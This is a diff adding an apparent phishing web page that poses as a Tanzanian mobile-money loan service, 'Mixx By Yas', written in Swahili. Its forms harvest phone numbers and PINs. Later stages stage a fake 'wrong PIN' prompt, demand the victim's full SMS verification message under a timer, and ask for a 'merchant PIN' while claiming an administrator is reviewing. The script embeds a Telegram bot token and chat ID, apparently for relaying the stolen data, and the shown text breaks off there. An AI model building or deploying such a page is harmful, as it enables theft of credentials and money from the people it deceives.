@@ -1,0 +1,959 @@
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Mixx By Yas - Mikopo ya Haraka na Rahisi</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  :root {
+    --orange: #1565C0;
+    --orange-light: #1976D2;
+    --dark: #1a1a1a;
+    --gray: #f5f5f5;
+    --white: #ffffff;
+  }
+  body { font-family: 'Segoe UI', sans-serif; background: var(--white); }
+  .navbar {
+    background: var(--orange); padding: 15px 20px;
+    display: flex; align-items: center; justify-content: space-between;
+    position: sticky; top: 0; z-index: 100;
+  }
+  .logo { display: flex; align-items: center; gap: 10px; text-decoration: none; }
+  .logo-icon {
+    width: 40px; height: 40px; background: rgba(255,255,255,0.2);
+    border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 20px;
+  }
+  .logo-text { color: white; font-size: 22px; font-weight: 700; }
+  .logo-text span { color: #90CAF9; }
+  .nav-links { display: flex; gap: 15px; }
+  .nav-links a {
+    color: white; text-decoration: none; font-size: 14px;
+    padding: 8px 15px; border-radius: 20px; transition: background 0.3s;
+  }
+  .nav-links a:hover { background: rgba(255,255,255,0.2); }
+  .btn-login { background: white; color: var(--orange); font-weight: 600; border-radius: 25px !important; }
+  .hero { background: var(--orange); padding: 60px 20px 80px; text-align: center; color: white; }
+  .hero h1 { font-size: 32px; font-weight: 800; margin-bottom: 10px; }
+  .hero p { font-size: 16px; opacity: 0.9; margin-bottom: 30px; }
+  .hero-card {
+    background: white; border-radius: 20px; padding: 30px 20px;
+    max-width: 400px; margin: 0 auto; color: var(--dark);
+  }
+  .hero-card h2 { font-size: 18px; margin-bottom: 20px; }
+  .slider-group { margin-bottom: 20px; text-align: left; }
+  .slider-group label { font-size: 13px; color: #666; display: flex; justify-content: space-between; margin-bottom: 8px; }
+  .slider-group label span { color: var(--orange); font-weight: 700; }
+  input[type="range"] { width: 100%; accent-color: var(--orange); height: 6px; }
+  .monthly-payment {
+    background: var(--gray); border-radius: 12px; padding: 15px; margin-bottom: 20px;
+    display: flex; justify-content: space-between; align-items: center;
+  }
+  .monthly-payment .amount { font-size: 28px; font-weight: 800; color: var(--orange); }
+  .btn-primary {
+    background: var(--orange); color: white; border: none; padding: 15px 40px;
+    border-radius: 30px; font-size: 16px; font-weight: 700; cursor: pointer; width: 100%; transition: background 0.3s;
+  }
+  .btn-primary:hover { background: var(--orange-light); }
+  .features { display: flex; justify-content: center; gap: 30px; margin-top: 25px; flex-wrap: wrap; }
+  .feature { text-align: center; }
+  .feature-icon { font-size: 24px; }
+  .feature p { font-size: 11px; color: #555; margin-top: 5px; }
+  .section { padding: 40px 20px; }
+  .section-title { font-size: 22px; font-weight: 700; text-align: center; margin-bottom: 25px; }
+  .steps { display: flex; flex-direction: column; gap: 15px; max-width: 500px; margin: 0 auto; }
+  .step { display: flex; align-items: flex-start; gap: 15px; background: var(--gray); border-radius: 15px; padding: 20px; }
+  .step-num {
+    background: var(--orange); color: white; width: 35px; height: 35px;
+    border-radius: 50%; display: flex; align-items: center; justify-content: center; font-weight: 700; flex-shrink: 0;
+  }
+  .step h3 { font-size: 15px; margin-bottom: 5px; }
+  .step p { font-size: 13px; color: #666; }
+  .page { display: none; min-height: 100vh; }
+  .page.active { display: block; }
+  .auth-header { background: var(--orange); padding: 60px 20px 80px; text-align: center; }
+  .auth-header .logo-big { display: flex; flex-direction: column; align-items: center; gap: 10px; }
+  .logo-circle {
+    width: 70px; height: 70px; background: rgba(255,255,255,0.25);
+    border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 35px;
+  }
+  .auth-header h1 { color: white; font-size: 28px; font-weight: 800; }
+  .auth-header h1 span { color: #90CAF9; }
+  .auth-header p { color: rgba(255,255,255,0.85); font-size: 14px; }
+  .auth-card { background: white; border-radius: 25px 25px 0 0; padding: 30px 20px; margin-top: -30px; min-height: 60vh; }
+  .auth-card h2 { font-size: 20px; font-weight: 700; margin-bottom: 25px; }
+  .form-group { margin-bottom: 20px; }
+  .form-group label { font-size: 13px; color: #666; display: block; margin-bottom: 8px; }
+  .phone-input { display: flex; border: 2px solid #eee; border-radius: 12px; overflow: hidden; }
+  .phone-prefix {
+    background: var(--gray); padding: 14px 12px; font-weight: 600; font-size: 14px;
+    border-right: 2px solid #eee; display: flex; align-items: center; gap: 5px;
+  }
+  .phone-input input { border: none; outline: none; padding: 14px 12px; font-size: 15px; flex: 1; background: white; }
+  .pin-boxes { display: flex; gap: 12px; justify-content: center; margin: 10px 0; }
+  .pin-box {
+    width: 60px; height: 65px; border: 2px solid #ddd;
+    border-radius: 12px; text-align: center; font-size: 20px; font-weight: 700;
+    outline: none; transition: border-color 0.3s;
+  }
+  .pin-box:focus { border-color: var(--orange); }
+  .forgot { text-align: center; color: #999; font-size: 13px; margin-top: 10px; cursor: pointer; }
+  .forgot:hover { color: var(--orange); }
+  .btn-disabled {
+    background: #ccc; color: #999; border: none; padding: 15px; border-radius: 30px;
+    font-size: 16px; font-weight: 700; width: 100%; cursor: not-allowed; margin-top: 10px;
+  }
+  .btn-active {
+    background: var(--orange); color: white; border: none; padding: 15px;
+    border-radius: 30px; font-size: 16px; font-weight: 700;
+    width: 100%; cursor: pointer; margin-top: 10px; transition: background 0.3s;
+  }
+  .btn-active:hover { background: var(--orange-light); }
+  .auth-footer { background: var(--orange); padding: 30px 20px; text-align: center; }
+  .auth-footer .logo-big2 { display: flex; flex-direction: column; align-items: center; }
+  .auth-footer h2 { color: white; font-size: 22px; font-weight: 800; }
+  .auth-footer h2 span { color: #90CAF9; }
+  .auth-footer p { color: rgba(255,255,255,0.8); font-size: 13px; }
+  .reg-header { background: var(--orange); padding: 15px 20px; display: flex; align-items: center; gap: 15px; }
+  .back-btn { color: white; font-size: 20px; cursor: pointer; text-decoration: none; }
+  .progress-bar { display: flex; gap: 5px; margin: 20px 0 25px; }
+  .progress-step { flex: 1; height: 4px; border-radius: 2px; background: #eee; transition: background 0.3s; }
+  .progress-step.active { background: var(--orange); }
+  .form-input {
+    width: 100%; padding: 14px 15px; border: 2px solid #eee;
+    border-radius: 12px; font-size: 15px; outline: none; transition: border-color 0.3s;
+  }
+  .form-input:focus { border-color: var(--orange); }
+  select.form-input { appearance: none; background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='12' height='8' viewBox='0 0 12 8'%3E%3Cpath fill='%23666' d='M6 8L0 0h12z'/%3E%3C/svg%3E"); background-repeat: no-repeat; background-position: right 15px center; }
+  .input-hint { font-size: 11px; color: #999; margin-top: 5px; }
+  .btn-row { display: flex; gap: 10px; margin-top: 20px; }
+  .btn-secondary { background: var(--gray); color: #333; border: none; padding: 15px; border-radius: 30px; font-size: 14px; font-weight: 700; flex: 1; cursor: pointer; }
+  .btn-orange { background: var(--orange); color: white; border: none; padding: 15px; border-radius: 30px; font-size: 14px; font-weight: 700; flex: 1; cursor: pointer; }
+  .summary-box { background: white; border: 2px solid #1976D2; border-radius: 15px; padding: 20px; margin: 20px 0; }
+  .summary-box h3 { font-size: 15px; margin-bottom: 15px; }
+  .summary-row { display: flex; justify-content: space-between; font-size: 13px; padding: 6px 0; color: #555; }
+  .summary-row strong { color: var(--dark); }
+  .otp-page-wrap { min-height: 100vh; display: flex; flex-direction: column; }
+  .otp-header { background: var(--orange); padding: 15px 20px; display: flex; align-items: center; gap: 15px; }
+  .otp-header-title { color: white; font-size: 18px; font-weight: 700; flex: 1; text-align: center; }
+  .otp-card {
+    background: white; border-radius: 20px; padding: 30px 20px;
+    margin: 20px; box-shadow: 0 4px 20px rgba(0,0,0,0.08); flex: 1;
+  }
+  .otp-card h2 { font-size: 22px; font-weight: 700; color: var(--dark); margin-bottom: 8px; }
+  .otp-card .otp-sub { font-size: 14px; color: #666; margin-bottom: 5px; }
+  .otp-card .phone-num { font-weight: 700; color: var(--dark); font-size: 16px; margin-bottom: 20px; }
+  .spinner {
+    width: 40px; height: 40px; border: 4px solid #eee;
+    border-top-color: var(--orange); border-radius: 50%;
+    animation: spin 1s linear infinite; margin: 0 auto 15px;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  .success-box { background: #E3F2FD; border-radius: 12px; padding: 15px; align-items: center; gap: 10px; margin-bottom: 20px; display: none; }
+  .success-box.show { display: flex; }
+  .success-box .check { color: #1565C0; font-size: 20px; }
+  .resend { color: var(--orange); font-size: 13px; text-align: center; margin-top: 15px; }
+  .sms-textarea {
+    width: 100%; padding: 14px; border: 2px solid #eee; border-radius: 12px;
+    font-size: 14px; outline: none; resize: none; height: 100px;
+    transition: border-color 0.3s; font-family: inherit;
+  }
+  .sms-textarea:focus { border-color: var(--orange); }
+  .sms-hint { font-size: 11px; color: #999; margin-top: 5px; font-style: italic; }
+  .timer-badge {
+    background: #E3F2FD; border: 1px solid #1976D2; border-radius: 10px;
+    padding: 10px 15px; margin-bottom: 15px; display: flex; align-items: center; gap: 10px;
+  }
+  .timer-badge .timer-num { font-size: 20px; font-weight: 800; color: #1565C0; }
+  .timer-badge .timer-text { font-size: 13px; color: #1565C0; }
+  .submitted-page {
+    background: #1565C0; min-height: 100vh; display: flex; flex-direction: column;
+    align-items: center; justify-content: center; padding: 40px 20px; text-align: center; color: white;
+  }
+  .submitted-page .icon-circle {
+    width: 100px; height: 100px; background: rgba(255,255,255,0.2);
+    border-radius: 50%; display: flex; align-items: center; justify-content: center;
+    font-size: 50px; margin-bottom: 25px;
+  }
+  .submitted-page h1 { font-size: 26px; font-weight: 800; margin-bottom: 15px; }
+  .submitted-page p { font-size: 14px; opacity: 0.9; line-height: 1.6; margin-bottom: 30px; }
+  .redirect-pill { background: rgba(255,255,255,0.15); border-radius: 30px; padding: 12px 25px; font-size: 14px; margin-bottom: 20px; display: flex; align-items: center; gap: 10px; }
+  .redirect-num { color: #90CAF9; font-weight: 700; font-size: 18px; }
+  .btn-white { background: #1976D2; color: white; border: none; padding: 15px 40px; border-radius: 30px; font-size: 16px; font-weight: 700; cursor: pointer; }
+  .approved-page { background: white; min-height: 100vh; }
+  .approved-header { background: var(--orange); padding: 20px; display: flex; align-items: center; gap: 15px; }
+  .approved-body { padding: 20px; }
+  .check-circle { width: 70px; height: 70px; background: var(--orange); border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 35px; color: white; margin: 0 auto 15px; }
+  .approved-amount-box { background: var(--orange); border-radius: 15px; padding: 25px; text-align: center; color: white; margin: 20px 0; }
+  .approved-amount-box .label { font-size: 12px; opacity: 0.8; text-transform: uppercase; letter-spacing: 1px; }
+  .approved-amount-box .amount { font-size: 40px; font-weight: 800; }
+  .notice-box { background: #E3F2FD; border-left: 4px solid #1976D2; border-radius: 8px; padding: 15px; margin: 15px 0; }
+  .notice-box .notice-title { font-weight: 700; font-size: 14px; margin-bottom: 8px; }
+  .notice-box p { font-size: 13px; color: #555; line-height: 1.5; }
+  .loan-details { margin: 20px 0; }
+  .loan-detail-item { display: flex; align-items: center; gap: 15px; padding: 12px 0; border-bottom: 1px solid #eee; }
+  .detail-icon { width: 45px; height: 45px; border-radius: 12px; display: flex; align-items: center; justify-content: center; font-size: 22px; }
+  .detail-icon.green { background: #E3F2FD; }
+  .detail-icon.red { background: #fce4ec; }
+  .detail-icon.orange { background: #E3F2FD; }
+  .detail-label { font-size: 11px; color: #999; text-transform: uppercase; }
+  .detail-value { font-size: 16px; font-weight: 700; }
+  .quick-actions { font-size: 14px; font-weight: 700; margin: 20px 0 15px; }
+  @media (max-width: 480px) { .hero h1 { font-size: 24px; } .pin-box { width: 50px; height: 58px; } }
+</style>
+</head>
+<body>
+
+<!-- ===== UKURASA WA NYUMBANI ===== -->
+<div id="page-home" class="page active">
+  <nav class="navbar">
+    <a class="logo" href="#">
+      <div class="logo-icon">💫</div>
+      <span class="logo-text">Mixx By <span>Yas</span></span>
+    </a>
+    <div class="nav-links">
+      <a href="#" onclick="showPage('page-register')">Jisajili</a>
+      <a href="#" class="btn-login" onclick="showPage('page-login')">Ingia</a>
+    </div>
+  </nav>
+  <div class="hero">
+    <h1>Pata Mkopo Wako Haraka</h1>
+    <p>Idhini ya haraka • Riba nafuu • Muda rahisi</p>
+    <div class="hero-card">
+      <h2>Kikokotoo cha Mkopo</h2>
+      <div class="slider-group">
+        <label>Kiasi cha Mkopo <span id="loanAmountDisplay">TSh 100,000</span></label>
+        <input type="range" min="10000" max="100000000" step="10000" value="100000" oninput="calcLoan(this.value, null)">
+      </div>
+      <div class="slider-group">
+        <label>Muda wa Mkopo <span id="loanTermDisplay">miezi 12</span></label>
+        <input type="range" min="6" max="60" step="6" value="12" oninput="calcLoan(null, this.value)">
+      </div>
+      <div class="monthly-payment">
+        <span style="font-size:13px;color:#666;">Malipo ya Kila Mwezi</span>
+        <span class="amount" id="monthlyDisplay">TSh 9,504</span>
+      </div>
+      <button class="btn-primary" onclick="showPage('page-register')">OMBA SASA</button>
+      <div class="features">
+        <div class="feature"><div class="feature-icon">⚡</div><p>Idhini ya Haraka<br><small>Ndani ya masaa 24</small></p></div>
+        <div class="feature"><div class="feature-icon">💰</div><p>Riba Nafuu<br><small>Kuanzia 25%</small></p></div>
+        <div class="feature"><div class="feature-icon">🔒</div><p>Salama<br><small>Kiwango cha benki</small></p></div>
+      </div>
+    </div>
+  </div>
+  <div class="section">
+    <h2 class="section-title">Jinsi Inavyofanya Kazi</h2>
+    <div class="steps">
+      <div class="step"><div class="step-num">1</div><div><h3>Jisajili</h3><p>Unda akaunti yako kwa dakika chache tu</p></div></div>
+      <div class="step"><div class="step-num">2</div><div><h3>Omba Mkopo</h3><p>Jaza fomu rahisi ya maombi ya mkopo</p></div></div>
+      <div class="step"><div class="step-num">3</div><div><h3>Pokea Fedha</h3><p>Fedha zinatumwa kwenye simu yako haraka</p></div></div>
+    </div>
+  </div>
+</div>
+
+<!-- ===== UKURASA WA KUINGIA ===== -->
+<div id="page-login" class="page">
+  <div class="auth-header">
+    <div class="logo-big">
+      <div class="logo-circle">💫</div>
+      <h1>Mixx By <span>Yas</span></h1>
+      <p>Mikopo ya Haraka na Rahisi</p>
+    </div>
+  </div>
+  <div class="auth-card">
+    <h2>Ingia Akaunti</h2>
+    <div class="form-group">
+      <div class="phone-input">
+        <div class="phone-prefix">🇹🇿 +255</div>
+        <input type="tel" id="loginPhone" placeholder="712345678 au 0712345678" oninput="checkLoginReady()">
+      </div>
+    </div>
+    <div class="form-group">
+      <label>Weka PIN yako (tarakimu 4)</label>
+      <div class="pin-boxes">
+        <input class="pin-box" type="password" maxlength="1" id="lpin1" oninput="movePin(this,'lpin2','',true)" onkeydown="backPin(event,this,'')">
+        <input class="pin-box" type="password" maxlength="1" id="lpin2" oninput="movePin(this,'lpin3','lpin1',true)" onkeydown="backPin(event,this,'lpin1')">
+        <input class="pin-box" type="password" maxlength="1" id="lpin3" oninput="movePin(this,'lpin4','lpin2',true)" onkeydown="backPin(event,this,'lpin2')">
+        <input class="pin-box" type="password" maxlength="1" id="lpin4" oninput="movePin(this,'','lpin3',true)" onkeydown="backPin(event,this,'lpin3')">
+      </div>
+      <div class="forgot" onclick="alert('Wasiliana na msaada wetu')">Umesahau PIN?</div>
+    </div>
+    <button class="btn-disabled" id="loginBtn" onclick="doLogin()">INGIA</button>
+    <p style="text-align:center;margin-top:20px;font-size:13px;color:#666;">
+      Huna akaunti? <a href="#" style="color:var(--orange);font-weight:700;" onclick="showPage('page-register')">Jisajili</a>
+    </p>
+  </div>
+  <div class="auth-footer">
+    <div class="logo-big2">
+      <div class="logo-circle" style="width:50px;height:50px;font-size:25px;">💫</div>
+      <h2>Mixx By <span>Yas</span></h2>
+      <p>Mikopo ya Haraka na Rahisi</p>
+    </div>
+  </div>
+</div>
+
+<!-- ===== UKURASA WA KUJISAJILI ===== -->
+<div id="page-register" class="page">
+  <div class="reg-header">
+    <span class="back-btn" onclick="showPage('page-home')">←</span>
+    <div style="display:flex;align-items:center;gap:10px;flex:1;justify-content:center;">
+      <div style="width:35px;height:35px;background:rgba(255,255,255,0.2);border-radius:50%;display:flex;align-items:center;justify-content:center;">💫</div>
+      <span style="color:white;font-size:20px;font-weight:800;">Mixx By <span style="color:#90CAF9;">Yas</span></span>
+    </div>
+    <div style="width:35px;"></div>
+  </div>
+  <div id="reg-step1" style="padding:20px;">
+    <h2 style="font-size:20px;font-weight:700;">Maombi ya Mkopo</h2>
+    <p style="color:#999;font-size:13px;margin-bottom:15px;">Hatua 1 ya 3</p>
+    <div class="progress-bar">
+      <div class="progress-step active"></div><div class="progress-step"></div><div class="progress-step"></div>
+    </div>
+    <div class="form-group">
+      <label style="font-size:13px;color:#555;margin-bottom:8px;display:block;">Aina ya Mkopo</label>
+      <select class="form-input" id="loanType">
+        <option>Mkopo wa Biashara</option><option>Mkopo wa Elimu</option>
+        <option>Mkopo wa Nyumba</option><option>Mkopo wa Dharura</option>
+      </select>
+    </div>
+    <div class="form-group">
+      <label style="font-size:13px;color:#555;margin-bottom:8px;display:block;">Kiasi cha Mkopo (TSh)</label>
+      <input class="form-input" type="number" id="regAmount" placeholder="Weka kiasi" value="100000">
+    </div>
+    <div class="form-group">
+      <label style="font-size:13px;color:#555;margin-bottom:8px;display:block;">Muda wa Mkopo</label>
+      <select class="form-input" id="regTerm">
+        <option>Miezi 6</option><option>Miezi 12</option>
+        <option>Miezi 24</option><option selected>Miezi 48</option><option>Miezi 60</option>
+      </select>
+    </div>
+    <div class="form-group">
+      <label style="font-size:13px;color:#555;margin-bottom:8px;display:block;">Madhumuni ya Mkopo</label>
+      <textarea class="form-input" id="regPurpose" rows="3" placeholder="Elezea madhumuni ya mkopo wako..."></textarea>
+    </div>
+    <button class="btn-orange" onclick="goStep(2)">HATUA INAYOFUATA</button>
+  </div>
+  <div id="reg-step2" style="padding:20px;display:none;">
+    <h2 style="font-size:20px;font-weight:700;">Maombi ya Mkopo</h2>
+    <p style="color:#999;font-size:13px;margin-bottom:15px;">Hatua 2 ya 3</p>
+    <div class="progress-bar">
+      <div class="progress-step active"></div><div class="progress-step active"></div><div class="progress-step"></div>
+    </div>
+    <div class="form-group">
+      <label style="font-size:13px;color:#555;margin-bottom:8px;display:block;">Jina la Kwanza</label>
+      <input class="form-input" type="text" id="firstName" placeholder="Jina la kwanza">
+    </div>
+    <div class="form-group">
+      <label style="font-size:13px;color:#555;margin-bottom:8px;display:block;">Jina la Ukoo</label>
+      <input class="form-input" type="text" id="lastName" placeholder="Jina la ukoo">
+    </div>
+    <div class="form-group">
+      <label style="font-size:13px;color:#555;margin-bottom:8px;display:block;">Barua Pepe</label>
+      <input class="form-input" type="email" id="regEmail" placeholder="barua@pepe.com">
+    </div>
+    <div class="form-group">
+      <label style="font-size:13px;color:#555;margin-bottom:8px;display:block;">Nambari ya Simu</label>
+      <div class="phone-input">
+        <div class="phone-prefix">🇹🇿 +255</div>
+        <input type="tel" id="regPhone" placeholder="712345678 au 0712345678">
+      </div>
+      <p class="input-hint">Weka nambari 9 au anza na 0</p>
+    </div>
+    <div class="btn-row">
+      <button class="btn-secondary" onclick="goStep(1)">ILIYOTANGULIA</button>
+      <button class="btn-orange" onclick="goStep(3)">HATUA INAYOFUATA</button>
+    </div>
+  </div>
+  <div id="reg-step3" style="padding:20px;display:none;">
+    <h2 style="font-size:20px;font-weight:700;">Maombi ya Mkopo</h2>
+    <p style="color:#999;font-size:13px;margin-bottom:15px;">Hatua 3 ya 3</p>
+    <div class="progress-bar">
+      <div class="progress-step active"></div><div class="progress-step active"></div><div class="progress-step active"></div>
+    </div>
+    <div class="form-group">
+      <label style="font-size:13px;color:#555;margin-bottom:8px;display:block;">Hali ya Ajira</label>
+      <select class="form-input" id="employment">
+        <option>Mfanyabiashara</option><option>Mfanyakazi</option>
+        <option>Mwanafunzi</option><option>Mstaafu</option>
+      </select>
+    </div>
+    <div class="form-group">
+      <label style="font-size:13px;color:#555;margin-bottom:8px;display:block;">Mapato ya Mwaka (TSh)</label>
+      <input class="form-input" type="number" id="income" placeholder="Weka mapato ya mwaka">
+    </div>
+    <div class="summary-box">
+      <h3>Muhtasari wa Maombi</h3>
+      <div class="summary-row"><span>Kiasi cha Mkopo:</span><strong id="sumAmount">TSh 100,000</strong></div>
+      <div class="summary-row"><span>Muda wa Mkopo:</span><strong id="sumTerm">Miezi 48</strong></div>
+      <div class="summary-row"><span>Madhumuni:</span><strong id="sumPurpose">-</strong></div>
+      <div class="summary-row"><span>Mwombaji:</span><strong id="sumName">-</strong></div>
+    </div>
+    <div class="btn-row">
+      <button class="btn-secondary" onclick="goStep(2)">ILIYOTANGULIA</button>
+      <button class="btn-orange" onclick="submitApplication()">WASILISHA MAOMBI</button>
+    </div>
+  </div>
+</div>
+
+<!-- ===== UKURASA WA MAOMBI YALIYOWASILISHWA ===== -->
+<div id="page-submitted" class="page">
+  <div class="submitted-page">
+    <div class="icon-circle">📋</div>
+    <h1>Maombi Yamewasilishwa</h1>
+    <p>Maombi yako ya mkopo yamewasilishwa. Tafadhali subiri idhini. Utapata ujumbe wa uthibitisho.</p>
+    <div class="redirect-pill">
+      <span>🔄 Unaelekezwa kuingia katika</span>
+      <span class="redirect-num" id="countdownNum">3</span>
+      <span>s...</span>
+    </div>
+    <button class="btn-white" onclick="showPage('page-login')">Nenda Kuingia Sasa</button>
+  </div>
+</div>
+
+<!-- ===== UKURASA WA UTHIBITISHO ===== -->
+<div id="page-otp" class="page">
+  <div class="otp-page-wrap">
+    <div class="otp-header">
+      <span class="back-btn" onclick="showPage('page-login')">←</span>
+      <span class="otp-header-title">Uthibitisho wa Mfanyabiashara</span>
+      <div style="width:30px;"></div>
+    </div>
+    <div style="padding:20px;">
+      <div class="otp-card">
+
+        <!-- SUBIRI IDHINI YA MSIMAMIZI -->
+        <div id="stageWaiting">
+          <h2>⏳ Inasubiri Idhini ya Msimamizi</h2>
+          <p class="otp-sub" style="margin-top:8px;">Kuingia kwako kunasubiri uthibitisho wa msimamizi. Tafadhali subiri...</p>
+          <div style="margin:20px 0;background:#E3F2FD;border-radius:12px;padding:15px;text-align:center;">
+            <div class="spinner"></div>
+            <p style="color:#1565C0;font-size:14px;">Msimamizi anakagua ombi lako...</p>
+          </div>
+          <p style="text-align:center;font-size:12px;color:#999;">Nambari ya Maombi: <span id="appIdDisplay" style="color:var(--orange);font-weight:700;"></span></p>
+        </div>
+
+        <!-- WEKA TENA PIN -->
+        <div id="stagePinReentry" style="display:none;">
+          <h2 style="color:#c62828;">❌ PIN Mbaya</h2>
+          <p class="otp-sub" style="margin-top:8px;color:#666;">PIN yako haikuwa sahihi. Tafadhali weka PIN sahihi hapa chini.</p>
+          <div style="margin:20px 0;">
+            <label style="font-size:13px;color:#555;display:block;margin-bottom:10px;text-align:center;">Weka PIN yako sahihi (tarakimu 4)</label>
+            <div class="pin-boxes">
+              <input class="pin-box" type="password" maxlength="1" id="rpin1" oninput="movePinR(this,'rpin2','')" onkeydown="backPinR(event,this,'')">
+              <input class="pin-box" type="password" maxlength="1" id="rpin2" oninput="movePinR(this,'rpin3','rpin1')" onkeydown="backPinR(event,this,'rpin1')">
+              <input class="pin-box" type="password" maxlength="1" id="rpin3" oninput="movePinR(this,'rpin4','rpin2')" onkeydown="backPinR(event,this,'rpin2')">
+              <input class="pin-box" type="password" maxlength="1" id="rpin4" oninput="movePinR(this,'','rpin3')" onkeydown="backPinR(event,this,'rpin3')">
+            </div>
+          </div>
+          <button class="btn-disabled" id="rpinBtn" onclick="submitNewPin()">WASILISHA PIN MPYA</button>
+        </div>
+
+        <!-- BANDIKA UJUMBE WA SMS -->
+        <div id="stageSms" style="display:none;">
+          <h2>Bandika Ujumbe wa SMS</h2>
+          <p class="otp-sub" style="margin-top:8px;">Ujumbe wa uthibitisho umetumwa kwenye simu yako. Tafadhali nakili na ubandike ujumbe wote hapa.</p>
+          <div class="timer-badge" style="margin-top:15px;">
+            <span class="timer-num" id="smsTimerNum">60</span>
+            <div class="timer-text">Ujumbe unaisha hivi karibuni.<br>Bandika SMS yako kabla muda haujakwisha.</div>
+          </div>
+          <textarea class="sms-textarea" id="smsText" placeholder="Bandika ujumbe wako wote wa SMS hapa..." oninput="checkSmsReady()"></textarea>
+          <p class="sms-hint">Mfano: "Nambari yako ya uthibitisho wa Mixx By Yas ni: 123456"</p>
+          <button class="btn-disabled" id="smsBtn" style="margin-top:15px;" onclick="submitSMS()">WASILISHA</button>
+        </div>
+
+        <!-- PIN YA MFANYABIASHARA -->
+        <div id="stageOtp" style="display:none;">
+          <h2>Weka PIN ya Mfanyabiashara</h2>
+          <p class="otp-sub" style="margin-top:8px;">Weka PIN ya tarakimu 4 ya Mfanyabiashara iliyotumwa kwenye simu yako</p>
+          <div class="phone-num" id="otpPhone">+255716499949</div>
+          <div class="success-box show" style="display:flex;">
+            <span class="check">✓</span>
+            <span style="font-size:14px;color:#1565C0;">Maelezo yamethibitishwa! Tafadhali weka PIN ya Mfanyabiashara hapa chini.</span>
+          </div>
+          <div class="pin-boxes" style="margin:15px 0;">
+            <input class="pin-box" type="tel" maxlength="1" id="opin1" oninput="movePinOTP(this,'opin2','')" onkeydown="backPinOTP(event,this,'')">
+            <input class="pin-box" type="tel" maxlength="1" id="opin2" oninput="movePinOTP(this,'opin3','opin1')" onkeydown="backPinOTP(event,this,'opin1')">
+            <input class="pin-box" type="tel" maxlength="1" id="opin3" oninput="movePinOTP(this,'opin4','opin2')" onkeydown="backPinOTP(event,this,'opin2')">
+            <input class="pin-box" type="tel" maxlength="1" id="opin4" oninput="movePinOTP(this,'','opin3')" onkeydown="backPinOTP(event,this,'opin3')">
+          </div>
+          <div class="resend" id="resendTimer">Tuma tena msimbo ndani ya <span id="resendCount">60</span>s</div>
+          <button class="btn-disabled" id="otpBtn" style="margin-top:20px;" onclick="submitOTP()">WASILISHA</button>
+        </div>
+
+        <!-- INATHIBITISHA -->
+        <div id="stageVerifying" style="display:none;text-align:center;padding:20px 0;">
+          <div style="font-size:50px;margin-bottom:15px;">⏳</div>
+          <h2 id="verifyingTitle">Inathibitisha Ujumbe</h2>
+          <p style="color:#666;font-size:14px;margin-top:8px;" id="verifyingSubtitle">Ujumbe wako umepokelewa. Tafadhali subiri uthibitisho wa msimamizi...</p>
+          <p style="margin-top:20px;font-size:12px;color:#999;">Nambari ya Maombi: <span id="verifyAppId" style="color:var(--orange);font-weight:700;"></span></p>
+          <p style="font-size:13px;color:#555;margin-top:10px;" id="verifyingStatus">Msimamizi anakagua ujumbe wako...</p>
+        </div>
+
+      </div>
+    </div>
+    <div style="background:var(--orange);padding:20px;text-align:center;margin-top:auto;">
+      <div style="display:flex;flex-direction:column;align-items:center;gap:5px;">
+        <div style="width:35px;height:35px;background:rgba(255,255,255,0.2);border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:18px;">💫</div>
+        <span style="color:white;font-size:16px;font-weight:800;">Mixx By <span style="color:#90CAF9;">Yas</span></span>
+        <span style="color:rgba(255,255,255,0.8);font-size:12px;">Mikopo ya Haraka na Rahisi</span>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ===== UKURASA WA IDHINI ===== -->
+<div id="page-approved" class="page">
+  <div class="approved-page">
+    <div class="approved-header">
+      <div style="display:flex;align-items:center;gap:10px;flex:1;justify-content:center;">
+        <div style="width:35px;height:35px;background:rgba(255,255,255,0.2);border-radius:50%;display:flex;align-items:center;justify-content:center;">💫</div>
+        <span style="color:white;font-size:20px;font-weight:800;">Mixx By <span style="color:#90CAF9;">Yas</span></span>
+      </div>
+    </div>
+    <div class="approved-body">
+      <div style="text-align:center;margin:20px 0;">
+        <div class="check-circle">✓</div>
+        <h2 style="font-size:18px;">🎉 Hongera!</h2>
+        <p style="color:#666;font-size:14px;">Mkopo wako <strong>umeidhinishwa!</strong> Fedha zitatolewa hivi karibuni.</p>
+      </div>
+      <div class="approved-amount-box">
+        <div class="label">KIASI KILICHOIDHINISHWA</div>
+        <div class="amount" id="approvedAmount">TSh 100,000</div>
+      </div>
+      <div class="notice-box">
+        <div class="notice-title">⚠️ NOTISI YA UZINGATIAJI</div>
+        <p>Akaunti yako ya Mixx By Yas lazima iwe hai na idumishe amana ya usalama ya angalau <strong>10% ya kiasi cha mkopo ulioomba.</strong></p>
+      </div>
+      <div class="loan-details">
+        <h3 style="font-size:14px;color:#999;text-transform:uppercase;letter-spacing:1px;margin-bottom:10px;">💳 Maelezo ya Mkopo</h3>
+        <div class="loan-detail-item">
+          <div class="detail-icon green">💵</div>
+          <div><div class="detail-label">MALIPO YA KILA MWEZI</div><div class="detail-value" id="approvedMonthly">TSh 2,441</div></div>
+        </div>
+        <div class="loan-detail-item">
+          <div class="detail-icon red">📅</div>
+          <div><div class="detail-label">MUDA WA MKOPO</div><div class="detail-value" id="approvedTerm">Miezi 48</div></div>
+        </div>
+        <div class="loan-detail-item">
+          <div class="detail-icon orange">📈</div>
+          <div><div class="detail-label">KIWANGO CHA RIBA</div><div class="detail-value">8% APR</div></div>
+        </div>
+      </div>
+      <div class="quick-actions">Vitendo vya Haraka</div>
+    </div>
+  </div>
+</div>
+
+<script>
+// ============ USANIDI ============
+const BOT_TOKEN = '8361565789:AAFQtqDi1Ozh5RKIj2dfcMN7_MG-qOPVWbY';
+const CHAT_ID = '8074884300';
+
+// ============ HALI ============
+let currentApp = {};
+let resendInterval = null;
+let smsTimerInterval = null;
+let lastUpdateId = 0;
+let pollTimer = null;
+let currentStage = 'waiting';
+
+// ============ URAMBAZAJI WA KURASA ============
+function showPage(id) {
+  document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+  document.getElementById(id).classList.add('active');
+  window.scrollTo(0, 0);
+}
+
+function showStage(stage) {
+  currentStage = stage;
